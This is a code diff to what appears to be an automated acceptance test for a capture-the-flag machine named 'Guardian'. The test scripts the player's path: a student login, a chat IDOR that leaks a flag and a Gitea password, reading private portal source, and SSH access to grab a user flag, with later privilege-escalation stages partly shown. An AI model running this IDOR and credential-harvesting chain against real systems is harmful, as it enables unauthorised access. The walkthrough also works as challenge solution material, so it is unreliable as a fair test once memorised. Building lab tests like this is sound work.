@@ -25,10 +25,10 @@ def check(condition: bool, label: str) -> None:
     print("PASS: " + label, flush=True)
 
 
-def recover_jamil_password() -> str:
+def recover_jamil_password(gitea_password: str) -> str:
     source_response = requests.get(
         GITEA + "/api/v1/repos/Guardian/" + PORTAL_REPO + "/contents/config/config.php",
-        auth=("jamil.enockson", "DHsNnk3V503"),
+        auth=("jamil.enockson", gitea_password),
         timeout=15,
     )
     check(source_response.status_code == 200, "player can read the private portal source")
@@ -36,7 +36,7 @@ def recover_jamil_password() -> str:
 
     seed_response = requests.get(
         GITEA + "/api/v1/repos/Guardian/" + PORTAL_REPO + "/contents/scripts/seed.php",
-        auth=("jamil.enockson", "DHsNnk3V503"),
+        auth=("jamil.enockson", gitea_password),
         timeout=15,
     )
     check(seed_response.status_code == 200, "player can read the private seed source")
@@ -96,8 +96,16 @@ def scp(password: str, source: Path, destination: str) -> None:
         raise SystemExit("FAIL: player could not transfer the module fixture: " + result.stderr[:500])
 
 
-def main() -> None:
-    password = recover_jamil_password()
+def run_privilege_stages(password: str) -> None:
+    foothold = ssh(password, "id -un && cat /home/jamil/user.txt")
+    foothold_lines = foothold.stdout.splitlines()
+    check(
+        foothold.returncode == 0
+        and foothold_lines
+        and foothold_lines[0].strip() == "jamil"
+        and foothold_lines[-1].strip() == FLAGS["jamil"],
+        "player retrieves the exact Jamil User Flag over OpenSSH",
+    )
 
     mark_script = r"""set -eu
 backup="/tmp/guardian-status-backup.$$"
@@ -227,6 +235,30 @@ sudo -n -u mark /opt/scripts/utilities/utilities.py system-status
         cleanup = ssh(password, "rm -f /tmp/guardian-player-marker.so /tmp/guardian-player-marker.conf")
         check(cleanup.returncode == 0, "player removes temporary Root-stage transfer files")
 
+    print("Guardian player privilege-stage acceptance passed", flush=True)
+
+
+def main() -> None:
+    student = requests.Session()
+    response = student.post(
+        PORTAL + "/login.php",
+        data={"username": "GU0142023", "password": "GU1234"},
+        allow_redirects=True,
+        timeout=20,
+    )
+    check(response.status_code == 200 and "My Courses" in response.text,
+          "player starts from the ordinary student portal account")
+    chat = student.get(
+        PORTAL + "/student/chat.php",
+        params={"chat_users[0]": "1", "chat_users[1]": "2"},
+        timeout=15,
+    )
+    check(chat.status_code == 200 and FLAGS["chat_idor"] in chat.text,
+          "player retrieves the exact Chat IDOR Flag")
+    gitea_match = re.search(r"password for Gitea:\\s*([^<\\s]+)", chat.text, re.IGNORECASE)
+    check(gitea_match is not None, "Chat IDOR reveals the Gitea credential")
+    password = recover_jamil_password(gitea_match.group(1))
+    run_privilege_stages(password)
     print("Guardian player privilege-stage acceptance passed", flush=True)
 
 
